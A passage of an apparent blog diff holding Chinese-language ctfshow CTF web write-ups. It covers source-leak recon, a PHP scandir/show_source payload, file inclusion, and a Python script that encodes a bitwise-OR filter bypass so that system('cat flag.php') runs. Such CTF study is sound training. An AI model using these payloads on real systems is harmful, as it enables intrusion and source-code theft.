stroke-linejoin="round"><path stroke="none" d="M0 0h24v24H0z"/><path d="M11.795 21H5a2 2 0 01-2-2V7a2 2 0 012-2h12a2 2 0 012 2v4"/><circle cx="18" cy="18" r="4"/><path d="M15 3v4"/><path d="M7 3v4"/><path d="M3 11h16"/><path d="M18 16.496V18l1 1"/></svg>
+<time class=article-time--published datetime=2026-12-15T00:00:00Z>2026-12-15</time></div></footer></div></header><section class=article-content><h2 id=信息搜集>信息搜集</h2><h3 id=web1>web1</h3><p>右键打开网页源代码</p><h3 id=web2>web2</h3><p>右键打不开，使用快捷键<code>ctrl+ U</code></p><h3 id=web3>web3</h3><p>F12打开开发者工具，定位到网络面板，展开所有的响应标头，向下滑找到flag</p><p>在 Web 里，“抓包”就是把浏览器和服务器之间的 HTTP/HTTPS 请求拦下来、看清楚、必要时改一改的过程，用来分析网站有哪些接口、传了什么参数、Cookie 里有什么等。最基础的是用浏览器自带的 F12 开发者工具里的 Network 面板：刷新页面或执行操作，就能看到每个请求的 URL、方法（GET/POST）、参数、请求头和响应内容，这是做信息搜集、理解网站数据流的必备手段。更进一步会用到 Burp Suite、Fiddler、Charles、mitmproxy 等“抓包代理”工具，把浏览器流量导到它们身上，这样不仅能查看，还能拦截并修改请求（比如改参数、改 Content-Type、伪造前端发不出来的奇怪请求），在 CTF 和 Web 安全测试中，抓包几乎是所有漏洞利用的起点。 这道入门题目里面，利用开发者工具的网络面板，对页面进行刷新，查看https://0853d982-ccf9-40d3-bfc0-0c86f69a89b2.challenge.ctf.show/这条记录，明显看到其响应体里的flag信息ctfshow{&mldr;}， 通过这次题目训练，对抓包有了较为基础的理解</p><h3 id=web4>web4</h3><p>题目提示robos.txt可能泄露信息，尝试访问url/robots.txt,响应结果出现flagishere.txt文件，又尝试访问url/flagishere.txt，拿到flag</p><p>robots.txt 是放在网站根目录下的一个纯文本文件，相当于一个用来告诉搜索引擎爬虫“哪些地方可以爬，哪些地方不要爬” 的说明书。这道入门题目中 ，提示了robots.txt的信息，进而可以在题目url中添加robots.txt的后缀，获取到/flagishere.txt的关键信息，继续访问/flagishere.txt的内容，获取到flag</p><h3 id=web5>web5</h3><p>根据题目提示：phps源码泄露有时候能帮上忙，在地址栏输入/index.phps，下载文件，打开后发现flag</p><p>phps泄露一般指的是服务器把 &ldquo;.phps&rdquo; 结尾的 PHP 源码文件直接当“高亮源码”给你看了，导致代码泄露，在ctf中，主要包括两种方式第一种比较基础，为直接修改后缀，添加index.phps的后缀可以直接下载php源码，进而直接获取flag等直接信息；第二种稍为进阶，利用/ robots.txt / 备份目录。这道题目提示为phps源码泄露，直接利用第一种方式，添加后缀直接下载源码，获取到flag信息</p><h3 id=web6>web6</h3><p>在url后加www.zip，然后得到文本文档，这个题需要注意的是点开文本文档是拿不到flag，需要把文件名复制到url后面回车得到</p><p>dirsearch脚本的初步使用与解压源码 dirsearch:一个用字典暴力枚举 Web 目录 / 文件的 Python 脚本;www.zip:把整站源码打包备份成 <a class=link href=http://www.zip/ target=_blank rel=noopener>www.zip</a> 放在网站根目录，却没做好访问控制，结果你可以直接通过 URL 把它下回来。先扫描，后访问，得到对应的flag信息。</p><h3 id=web7>web7</h3><p>直接访问url/.git/index.php</p><p>版本控制与git仓库的初步理解 Git 是一个分布式的版本控制系统，广泛应用于代码管理。它允许开发者追踪项目文件的更改历史，并协作开发。 Git 泄露 、版本控制漏洞是常见的安全问题，在开发者没有适当配置 Git 的情况下，直接利用dirsearch进行扫描，得到对应的git文件与ok状态的访问地址；之后直接进行访问，得到对应的flag</p><h3 id=web8>web8</h3><p>直接访问url/.svn/</p><p>版本控制与svn仓库的初步理解 在 CTF Web 题中， SVN（Subversion）和版本控制系统经常作为 漏洞和信息泄露的来源 ，类似于 Git，但其工作方式和使用场景有所不同。通过对 SVN 版本控制系统的配置不当或目录泄露，攻击者可以访问到项目的源代码、历史记录、敏感信息甚至是 flag。 svn泄露 、版本控制漏洞是常见的安全问题，在开发人员和系统管理员忽略配置 svn的情况下，直接利用dirsearch进行扫描，得到对应的.svn文件与ok状态的访问地址；之后直接进行访问，得到对应的flag</p><h3 id=web9>web9</h3><p>直接访问url/index.php.swp</p><p>vim缓存信息泄露的初步理解 “vim 缓存信息泄露”，本质就是出题人 / 开发在服务器上用 vim 编辑源码 ，留下了各种 编辑器缓存 / 备份文件 （<code>.swp</code>、<code>~</code>、<code>.bak</code> 等），结果这些文件也被 Web 服务器当成普通文件对外开放了，导致 <strong>源代码泄露</strong> 。 根据提示信息，采取手动猜路径的方法，直接得到.swp文件，得到flag。</p><h3 id=web10>web10</h3><p>F12,cookie中包含flag，url解码</p><p>cookie的初步理解 在ctf中， cooki相当于“服务器放在你浏览器里的小纸条，你用它上交‘身份’，而我们要想法看懂、改掉甚至伪造这张纸条。 根据题目中对于cookie的提示，先采用最简单的抓包方式，直接利用f12开发者工具进行抓包，获取到对应的信息如下，从中可以明显看到cookie中包含flag信息</p><h3 id=web11>web11</h3><p>通过dns检查查询flag <a class=link href=https://zijian.aliyun.com/ target=_blank rel=noopener>https://zijian.aliyun.com/</a> TXT 记录，一般指为某个主机名或域名设置的说明。</p><p>查找flag.ctfshow.com域名下的txt记录</p><p>由于动态更新，txt记录会变，最终flag flag{just_seesee}</p><h3 id=web12>web12</h3><p>查看robots.txt文件</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
 </span><span class=lnt>2
 </span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>User-agent: *
 </span></span><span class=line><span class=cl>Disallow: /admin/
@@ -52,7 +52,321 @@
 </span></span><span class=line><span class=cl>)
 </span></span></code></pre></td></tr></table></div></div><p><em>注意：此时 <code>flag.php</code> 的索引是 <strong>2</strong>。</em></p></li></ol><h4 id=第四步移动指针定位文件>第四步：移动指针定位文件</h4><p>这是最关键的一步。我们需要让 PHP 的“准星”对准 <code>flag.php</code>。</p><ol><li><strong>尝试反转数组</strong>： <code>?c=print_r(array_reverse(scandir(pos(localeconv()))));</code><ul><li><strong>结果</strong>：<code>Array ( [0] => index.php [1] => flag.php [2] => .. [3] => . )</code></li><li><strong>分析</strong>：此时 <code>flag.php</code> 排在<strong>第二个</strong>位置。</li></ul></li><li><strong>使用 <code>next()</code> 移动指针</strong>： 在 PHP 中，数组刚产生时指针指向第一个（<code>index.php</code>）。调用 <code>next()</code> 后，指针会向后移动一位，指向 <code>flag.php</code>。</li></ol><h4 id=第五步读取文件源码最终-payload>第五步：读取文件源码（最终 Payload）</h4><p>现在万事俱备，我们要把 <code>print_r</code> 换成能读取文件内容的函数（如 <code>show_source</code> 或 <code>highlight_file</code>）。</p><p><strong>操作步骤：</strong></p><ol><li><p>在浏览器地址栏输入最终 Payload：</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
 </span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>?c=show_source(next(array_reverse(scandir(pos(localeconv())))));
-</span></span></code></pre></td></tr></table></div></div></li><li><p><strong>按下回车</strong>。</p></li><li><p><strong>查看结果</strong>：页面上会直接喷出 <code>flag.php</code> 的源代码（通常带有语法高亮）。</p></li></ol><h2 id=文件包含>文件包含</h2><h3 id=web78>web78</h3><p>源码使用 <code>include($file)</code> 包含用户提交的文件，存在文件包含漏洞。直接包含 <code>flag.php</code> 会执行 PHP，无法看到源码，因此利用 <code>php://filter</code> 将文件内容进行 Base64 编码后输出。</p><p>Payload：</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span></span></code></pre></td></tr></table></div></div></li><li><p><strong>按下回车</strong>。</p></li><li><p><strong>查看结果</strong>：页面上会直接喷出 <code>flag.php</code> 的源代码（通常带有语法高亮）。</p></li></ol><h3 id=web41>web41</h3><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span><span class=lnt>2
+</span><span class=lnt>3
+</span><span class=lnt>4
+</span><span class=lnt>5
+</span><span class=lnt>6
+</span><span class=lnt>7
+</span><span class=lnt>8
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-php data-lang=php><span class=line><span class=cl><span class=k>if</span><span class=p>(</span><span class=nx>isset</span><span class=p>(</span><span class=nv>$_POST</span><span class=p>[</span><span class=s1>&#39;c&#39;</span><span class=p>])){</span>
+</span></span><span class=line><span class=cl>    <span class=nv>$c</span> <span class=o>=</span> <span class=nv>$_POST</span><span class=p>[</span><span class=s1>&#39;c&#39;</span><span class=p>];</span>
+</span></span><span class=line><span class=cl><span class=k>if</span><span class=p>(</span><span class=o>!</span><span class=nx>preg_match</span><span class=p>(</span><span class=s1>&#39;/[0-9]|[a-z]|\^|\+|\~|\$|\[|\]|\{|\}|\&amp;|\-/i&#39;</span><span class=p>,</span> <span class=nv>$c</span><span class=p>)){</span>
+</span></span><span class=line><span class=cl>        <span class=k>eval</span><span class=p>(</span><span class=s2>&#34;echo(</span><span class=si>$c</span><span class=s2>);&#34;</span><span class=p>);</span>
+</span></span><span class=line><span class=cl>    <span class=p>}</span>
+</span></span><span class=line><span class=cl><span class=p>}</span><span class=k>else</span><span class=p>{</span>
+</span></span><span class=line><span class=cl>    <span class=nx>highlight_file</span><span class=p>(</span><span class=no>__FILE__</span><span class=p>);</span>
+</span></span><span class=line><span class=cl><span class=p>}</span>
+</span></span></code></pre></td></tr></table></div></div><p>分析正则，它会匹配任意一个数字字符、小写字母、"^"、"+"、"~"、"$"、&rdquo;["、"]"、"{"、"}"、"&" 或 &ldquo;-"，并且在匹配时忽略大小写。可以说过滤了大部分绕过方式，但是还剩下&rdquo;|&ldquo;没有过滤。所以这道题的目的就是要我们使用ascii码为0-255中没有被过滤的字符进行或运算，从而得到被绕过的字符。</p><p>首先对ascii从0-255所有字符中筛选出未被过滤的字符，然后两两进行或运算，存储结果。
+跟据题目要求，构造payload的原型，并将原型替换为或运算的结果
+使用POST请求发送c,获取flag</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt> 1
+</span><span class=lnt> 2
+</span><span class=lnt> 3
+</span><span class=lnt> 4
+</span><span class=lnt> 5
+</span><span class=lnt> 6
+</span><span class=lnt> 7
+</span><span class=lnt> 8
+</span><span class=lnt> 9
+</span><span class=lnt>10
+</span><span class=lnt>11
+</span><span class=lnt>12
+</span><span class=lnt>13
+</span><span class=lnt>14
+</span><span class=lnt>15
+</span><span class=lnt>16
+</span><span class=lnt>17
+</span><span class=lnt>18
+</span><span class=lnt>19
+</span><span class=lnt>20
+</span><span class=lnt>21
+</span><span class=lnt>22
+</span><span class=lnt>23
+</span><span class=lnt>24
+</span><span class=lnt>25
+</span><span class=lnt>26
+</span><span class=lnt>27
+</span><span class=lnt>28
+</span><span class=lnt>29
+</span><span class=lnt>30
+</span><span class=lnt>31
+</span><span class=lnt>32
+</span><span class=lnt>33
+</span><span class=lnt>34
+</span><span class=lnt>35
+</span><span class=lnt>36
+</span><span class=lnt>37
+</span><span class=lnt>38
+</span><span class=lnt>39
+</span><span class=lnt>40
+</span><span class=lnt>41
+</span><span class=lnt>42
+</span><span class=lnt>43
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-python data-lang=python><span class=line><span class=cl><span class=kn>import</span> <span class=nn>re</span>
+</span></span><span class=line><span class=cl><span class=kn>import</span> <span class=nn>requests</span>
+</span></span><span class=line><span class=cl><span class=kn>import</span> <span class=nn>urllib3</span>
+</span></span><span class=line><span class=cl><span class=n>urllib3</span><span class=o>.</span><span class=n>disable_warnings</span><span class=p>(</span><span class=n>urllib3</span><span class=o>.</span><span class=n>exceptions</span><span class=o>.</span><span class=n>InsecureRequestWarning</span><span class=p>)</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=n>url</span><span class=o>=</span><span class=s2>&#34;https://0da55410-d13d-4e2d-a976-418ee4981bb2.challenge.ctf.show&#34;</span>  <span class=c1>#根据不同修改</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=n>a</span><span class=o>=</span><span class=p>[]</span>
+</span></span><span class=line><span class=cl><span class=n>ans1</span><span class=o>=</span><span class=s2>&#34;&#34;</span>
+</span></span><span class=line><span class=cl><span class=n>ans2</span><span class=o>=</span><span class=s2>&#34;&#34;</span>
+</span></span><span class=line><span class=cl><span class=k>for</span> <span class=n>i</span> <span class=ow>in</span> <span class=nb>range</span><span class=p>(</span><span class=mi>0</span><span class=p>,</span><span class=mi>256</span><span class=p>):</span>
+</span></span><span class=line><span class=cl>    <span class=n>c</span><span class=o>=</span><span class=nb>chr</span><span class=p>(</span><span class=n>i</span><span class=p>)</span>
+</span></span><span class=line><span class=cl>    <span class=n>tmp</span> <span class=o>=</span> <span class=n>re</span><span class=o>.</span><span class=k>match</span><span class=p>(</span><span class=sa>r</span><span class=s1>&#39;[0-9]|[a-z]|\^|\+|\~|\$|\[|\]|\{|\}|\&amp;|\-&#39;</span><span class=p>,</span><span class=n>c</span><span class=p>,</span> <span class=n>re</span><span class=o>.</span><span class=n>I</span><span class=p>)</span>
+</span></span><span class=line><span class=cl>    <span class=k>if</span><span class=p>(</span><span class=n>tmp</span><span class=p>):</span>
+</span></span><span class=line><span class=cl>        <span class=k>continue</span>
+</span></span><span class=line><span class=cl>        <span class=c1>#print(tmp.group(0))</span>
+</span></span><span class=line><span class=cl>    <span class=k>else</span><span class=p>:</span>
+</span></span><span class=line><span class=cl>        <span class=n>a</span><span class=o>.</span><span class=n>append</span><span class=p>(</span><span class=n>i</span><span class=p>)</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=c1># eval(&#34;echo($c);&#34;);</span>
+</span></span><span class=line><span class=cl><span class=n>mya</span><span class=o>=</span><span class=s2>&#34;system&#34;</span>  <span class=c1>#函数名 这里修改！</span>
+</span></span><span class=line><span class=cl><span class=n>myb</span><span class=o>=</span><span class=s2>&#34;ls&#34;</span>      <span class=c1>#参数 </span>
+</span></span><span class=line><span class=cl><span class=k>def</span> <span class=nf>myfun</span><span class=p>(</span><span class=n>k</span><span class=p>,</span><span class=n>my</span><span class=p>):</span>
+</span></span><span class=line><span class=cl>    <span class=k>global</span> <span class=n>ans1</span>
+</span></span><span class=line><span class=cl>    <span class=k>global</span> <span class=n>ans2</span>
+</span></span><span class=line><span class=cl>    <span class=k>for</span> <span class=n>i</span> <span class=ow>in</span> <span class=nb>range</span> <span class=p>(</span><span class=mi>0</span><span class=p>,</span><span class=nb>len</span><span class=p>(</span><span class=n>a</span><span class=p>)):</span>
+</span></span><span class=line><span class=cl>        <span class=k>for</span> <span class=n>j</span> <span class=ow>in</span> <span class=nb>range</span><span class=p>(</span><span class=n>i</span><span class=p>,</span><span class=nb>len</span><span class=p>(</span><span class=n>a</span><span class=p>)):</span>
+</span></span><span class=line><span class=cl>            <span class=k>if</span><span class=p>(</span><span class=n>a</span><span class=p>[</span><span class=n>i</span><span class=p>]</span><span class=o>|</span><span class=n>a</span><span class=p>[</span><span class=n>j</span><span class=p>]</span><span class=o>==</span><span class=nb>ord</span><span class=p>(</span><span class=n>my</span><span class=p>[</span><span class=n>k</span><span class=p>])):</span>
+</span></span><span class=line><span class=cl>                <span class=n>ans1</span><span class=o>+=</span><span class=nb>chr</span><span class=p>(</span><span class=n>a</span><span class=p>[</span><span class=n>i</span><span class=p>])</span>
+</span></span><span class=line><span class=cl>                <span class=n>ans2</span><span class=o>+=</span><span class=nb>chr</span><span class=p>(</span><span class=n>a</span><span class=p>[</span><span class=n>j</span><span class=p>])</span>
+</span></span><span class=line><span class=cl>                <span class=k>return</span><span class=p>;</span>
+</span></span><span class=line><span class=cl><span class=k>for</span> <span class=n>k</span> <span class=ow>in</span> <span class=nb>range</span><span class=p>(</span><span class=mi>0</span><span class=p>,</span><span class=nb>len</span><span class=p>(</span><span class=n>mya</span><span class=p>)):</span>
+</span></span><span class=line><span class=cl>    <span class=n>myfun</span><span class=p>(</span><span class=n>k</span><span class=p>,</span><span class=n>mya</span><span class=p>)</span>
+</span></span><span class=line><span class=cl><span class=n>data1</span><span class=o>=</span><span class=s2>&#34;(</span><span class=se>\&#34;</span><span class=s2>&#34;</span><span class=o>+</span><span class=n>ans1</span><span class=o>+</span><span class=s2>&#34;</span><span class=se>\&#34;</span><span class=s2>|</span><span class=se>\&#34;</span><span class=s2>&#34;</span><span class=o>+</span><span class=n>ans2</span><span class=o>+</span><span class=s2>&#34;</span><span class=se>\&#34;</span><span class=s2>)&#34;</span>
+</span></span><span class=line><span class=cl><span class=n>ans1</span><span class=o>=</span><span class=s2>&#34;&#34;</span>
+</span></span><span class=line><span class=cl><span class=n>ans2</span><span class=o>=</span><span class=s2>&#34;&#34;</span>
+</span></span><span class=line><span class=cl><span class=k>for</span> <span class=n>k</span> <span class=ow>in</span> <span class=nb>range</span><span class=p>(</span><span class=mi>0</span><span class=p>,</span><span class=nb>len</span><span class=p>(</span><span class=n>myb</span><span class=p>)):</span>
+</span></span><span class=line><span class=cl>    <span class=n>myfun</span><span class=p>(</span><span class=n>k</span><span class=p>,</span><span class=n>myb</span><span class=p>)</span>
+</span></span><span class=line><span class=cl><span class=n>data2</span><span class=o>=</span><span class=s2>&#34;(</span><span class=se>\&#34;</span><span class=s2>&#34;</span><span class=o>+</span><span class=n>ans1</span><span class=o>+</span><span class=s2>&#34;</span><span class=se>\&#34;</span><span class=s2>|</span><span class=se>\&#34;</span><span class=s2>&#34;</span><span class=o>+</span><span class=n>ans2</span><span class=o>+</span><span class=s2>&#34;</span><span class=se>\&#34;</span><span class=s2>)&#34;</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=n>data</span><span class=o>=</span><span class=p>{</span><span class=s2>&#34;c&#34;</span><span class=p>:</span><span class=n>data1</span><span class=o>+</span><span class=n>data2</span><span class=p>}</span>
+</span></span><span class=line><span class=cl><span class=n>r</span><span class=o>=</span><span class=n>requests</span><span class=o>.</span><span class=n>post</span><span class=p>(</span><span class=n>url</span><span class=o>=</span><span class=n>url</span><span class=p>,</span><span class=n>data</span><span class=o>=</span><span class=n>data</span><span class=p>,</span><span class=n>verify</span><span class=o>=</span><span class=kc>False</span><span class=p>)</span>
+</span></span><span class=line><span class=cl><span class=nb>print</span><span class=p>(</span><span class=n>r</span><span class=o>.</span><span class=n>text</span><span class=p>)</span>
+</span></span></code></pre></td></tr></table></div></div><p>运行结果</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span><span class=lnt>2
+</span><span class=lnt>3
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-python data-lang=python><span class=line><span class=cl><span class=n>flag</span><span class=o>.</span><span class=n>php</span>
+</span></span><span class=line><span class=cl><span class=n>index</span><span class=o>.</span><span class=n>php</span>
+</span></span><span class=line><span class=cl><span class=n>index</span><span class=o>.</span><span class=n>php</span>
+</span></span></code></pre></td></tr></table></div></div><p>将里面的ls改成cat flag.php再运行即可得到flag</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt> 1
+</span><span class=lnt> 2
+</span><span class=lnt> 3
+</span><span class=lnt> 4
+</span><span class=lnt> 5
+</span><span class=lnt> 6
+</span><span class=lnt> 7
+</span><span class=lnt> 8
+</span><span class=lnt> 9
+</span><span class=lnt>10
+</span><span class=lnt>11
+</span><span class=lnt>12
+</span><span class=lnt>13
+</span><span class=lnt>14
+</span><span class=lnt>15
+</span><span class=lnt>16
+</span><span class=lnt>17
+</span><span class=lnt>18
+</span><span class=lnt>19
+</span><span class=lnt>20
+</span><span class=lnt>21
+</span><span class=lnt>22
+</span><span class=lnt>23
+</span><span class=lnt>24
+</span><span class=lnt>25
+</span><span class=lnt>26
+</span><span class=lnt>27
+</span><span class=lnt>28
+</span><span class=lnt>29
+</span><span class=lnt>30
+</span><span class=lnt>31
+</span><span class=lnt>32
+</span><span class=lnt>33
+</span><span class=lnt>34
+</span><span class=lnt>35
+</span><span class=lnt>36
+</span><span class=lnt>37
+</span><span class=lnt>38
+</span><span class=lnt>39
+</span><span class=lnt>40
+</span><span class=lnt>41
+</span><span class=lnt>42
+</span><span class=lnt>43
+</span><span class=lnt>44
+</span><span class=lnt>45
+</span><span class=lnt>46
+</span><span class=lnt>47
+</span><span class=lnt>48
+</span><span class=lnt>49
+</span><span class=lnt>50
+</span><span class=lnt>51
+</span><span class=lnt>52
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-python data-lang=python><span class=line><span class=cl><span class=c1># ==================== 代码注释 ====================</span>
+</span></span><span class=line><span class=cl><span class=c1>#</span>
+</span></span><span class=line><span class=cl><span class=c1># 1. 作用</span>
+</span></span><span class=line><span class=cl><span class=c1>#    用允许使用的字符，通过 PHP 字符串按位或运算构造函数名和参数，</span>
+</span></span><span class=line><span class=cl><span class=c1>#    尝试绕过禁止直接输入字母、数字的过滤规则。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    本例的目标调用是 system(&#34;ls&#34;)和system(&#34;cat flag.php&#34;)。</span>
+</span></span><span class=line><span class=cl><span class=c1>#</span>
+</span></span><span class=line><span class=cl><span class=c1># 2. 可用字符集合 a</span>
+</span></span><span class=line><span class=cl><span class=c1>#    遍历 0～255 对应的字符，使用正则排除数字、英文字母和指定符号，</span>
+</span></span><span class=line><span class=cl><span class=c1>#    将剩余字符的编码存入列表 a。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    re.I 表示忽略大小写，因此大小写英文字母都会被排除。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    正则需要根据题目的服务端过滤规则修改。</span>
+</span></span><span class=line><span class=cl><span class=c1>#</span>
+</span></span><span class=line><span class=cl><span class=c1># 3. 按位或原理</span>
+</span></span><span class=line><span class=cl><span class=c1>#    PHP 中，两个字符串执行 | 运算，会对对应字节进行按位或。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    例如：</span>
+</span></span><span class=line><span class=cl><span class=c1>#        &#34;@&#34; 的编码为 0x40，二进制为 01000000</span>
+</span></span><span class=line><span class=cl><span class=c1>#        &#34;/&#34; 的编码为 0x2F，二进制为 00101111</span>
+</span></span><span class=line><span class=cl><span class=c1>#        两者按位或得到           01101111，即字符 &#34;o&#34;</span>
+</span></span><span class=line><span class=cl><span class=c1>#    因此，PHP 表达式 &#34;@&#34; | &#34;/&#34; 的结果是 &#34;o&#34;。</span>
+</span></span><span class=line><span class=cl><span class=c1>#</span>
+</span></span><span class=line><span class=cl><span class=c1># 4. myfun(k, my)</span>
+</span></span><span class=line><span class=cl><span class=c1>#    my 表示目标字符串，k 表示当前需要构造的字符位置。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    ord(my[k]) 获取目标字符的编码。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    函数从 a 中寻找两个编码，使 a[i] | a[j] 等于目标编码。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    找到后，将两个字符分别追加到 ans1 和 ans2。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    由于 x | y 等于 y | x，j 从 i 开始，避免重复搜索。</span>
+</span></span><span class=line><span class=cl><span class=c1>#</span>
+</span></span><span class=line><span class=cl><span class=c1># 5. 构造函数名和参数</span>
+</span></span><span class=line><span class=cl><span class=c1>#    mya 保存函数名 &#34;system&#34;，myb 保存参数 &#34;ls/cat flag.php&#34;。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    第一次循环构造函数名，生成 data1。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    清空 ans1、ans2 后，第二次循环构造参数，生成 data2。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    data1 和 data2 的形式都是：(&#34;字符串1&#34;|&#34;字符串2&#34;)。</span>
+</span></span><span class=line><span class=cl><span class=c1>#</span>
+</span></span><span class=line><span class=cl><span class=c1># 6. 拼接载荷</span>
+</span></span><span class=line><span class=cl><span class=c1>#    data1 + data2 是 Python 字符串拼接，结果形式为：</span>
+</span></span><span class=line><span class=cl><span class=c1>#        (&#34;编码串1&#34;|&#34;编码串2&#34;)(&#34;编码串3&#34;|&#34;编码串4&#34;)</span>
+</span></span><span class=line><span class=cl><span class=c1>#    PHP 计算按位或表达式后，得到类似：</span>
+</span></span><span class=line><span class=cl><span class=c1>#        (&#34;system&#34;)(&#34;ls/cat flag.php&#34;)</span>
+</span></span><span class=line><span class=cl><span class=c1>#    在支持这种表达式调用形式的 PHP 执行上下文中，可调用对应函数。</span>
+</span></span><span class=line><span class=cl><span class=c1>#</span>
+</span></span><span class=line><span class=cl><span class=c1># 7. 发送请求</span>
+</span></span><span class=line><span class=cl><span class=c1>#    data 将载荷放入表单参数 c，通过 POST 提交给目标地址。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    verify=False 关闭 HTTPS 证书校验。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    disable_warnings() 隐藏关闭证书校验产生的警告。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    print(r.text) 输出服务器返回的响应内容。</span>
+</span></span><span class=line><span class=cl><span class=c1>#</span>
+</span></span><span class=line><span class=cl><span class=c1># 8. 注意事项</span>
+</span></span><span class=line><span class=cl><span class=c1>#    能否成功取决于服务端如何执行参数 c、过滤规则和 PHP 环境。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    如果某个目标字符找不到对应组合，原代码不会报错，会生成缺字的载荷。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    原代码也没有处理双引号、反斜杠等字符的 PHP 字符串转义。</span>
+</span></span><span class=line><span class=cl><span class=c1>#    载荷末尾是否需要分号，需要根据服务端的代码拼接方式判断。</span>
+</span></span></code></pre></td></tr></table></div></div><h3 id=web42>web42</h3><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span><span class=lnt>2
+</span><span class=lnt>3
+</span><span class=lnt>4
+</span><span class=lnt>5
+</span><span class=lnt>6
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-php data-lang=php><span class=line><span class=cl><span class=k>if</span><span class=p>(</span><span class=nx>isset</span><span class=p>(</span><span class=nv>$_GET</span><span class=p>[</span><span class=s1>&#39;c&#39;</span><span class=p>])){</span>
+</span></span><span class=line><span class=cl>    <span class=nv>$c</span><span class=o>=</span><span class=nv>$_GET</span><span class=p>[</span><span class=s1>&#39;c&#39;</span><span class=p>];</span>
+</span></span><span class=line><span class=cl>    <span class=nx>system</span><span class=p>(</span><span class=nv>$c</span><span class=o>.</span><span class=s2>&#34; &gt;/dev/null 2&gt;&amp;1&#34;</span><span class=p>);</span>
+</span></span><span class=line><span class=cl><span class=p>}</span><span class=k>else</span><span class=p>{</span>
+</span></span><span class=line><span class=cl>    <span class=nx>highlight_file</span><span class=p>(</span><span class=no>__FILE__</span><span class=p>);</span>
+</span></span><span class=line><span class=cl><span class=p>}</span>
+</span></span></code></pre></td></tr></table></div></div><p>将 get 请求传递的 c 的内容与后面内容进行拼接后作为 system 函数的参数；</p><p><code>>/dev/null 2>&amp;1</code> 是 Linux / Shell 里的重定向写法，作用：<strong>把标准输出、标准错误全部丢掉，不打印任何信息</strong>。所以没有回显，需要用分隔命令将命令分隔开</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span><span class=lnt>2
+</span><span class=lnt>3
+</span><span class=lnt>4
+</span><span class=lnt>5
+</span><span class=lnt>6
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>分隔命令：
+</span></span><span class=line><span class=cl>;	//分号应该是最好理解的
+</span></span><span class=line><span class=cl>|	//只执行后面那条命令
+</span></span><span class=line><span class=cl>||	//只执行前面那条命令
+</span></span><span class=line><span class=cl>&amp;	//两条命令都会执行
+</span></span><span class=line><span class=cl>&amp;&amp;	//两条命令都会执行
+</span></span></code></pre></td></tr></table></div></div><p>（1）使用分号 ;</p><p>（2）使用逻辑或 ||</p><p>（3）使用 && 或者 & 注：&需要url编码</p><p>Payload：<code>?c=cat flag.php;</code></p><h3 id=web43>web43</h3><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span><span class=lnt>2
+</span><span class=lnt>3
+</span><span class=lnt>4
+</span><span class=lnt>5
+</span><span class=lnt>6
+</span><span class=lnt>7
+</span><span class=lnt>8
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-php data-lang=php><span class=line><span class=cl><span class=k>if</span><span class=p>(</span><span class=nx>isset</span><span class=p>(</span><span class=nv>$_GET</span><span class=p>[</span><span class=s1>&#39;c&#39;</span><span class=p>])){</span>
+</span></span><span class=line><span class=cl>    <span class=nv>$c</span><span class=o>=</span><span class=nv>$_GET</span><span class=p>[</span><span class=s1>&#39;c&#39;</span><span class=p>];</span>
+</span></span><span class=line><span class=cl>    <span class=k>if</span><span class=p>(</span><span class=o>!</span><span class=nx>preg_match</span><span class=p>(</span><span class=s2>&#34;/\;|cat/i&#34;</span><span class=p>,</span> <span class=nv>$c</span><span class=p>)){</span>
+</span></span><span class=line><span class=cl>        <span class=nx>system</span><span class=p>(</span><span class=nv>$c</span><span class=o>.</span><span class=s2>&#34; &gt;/dev/null 2&gt;&amp;1&#34;</span><span class=p>);</span>
+</span></span><span class=line><span class=cl>    <span class=p>}</span>
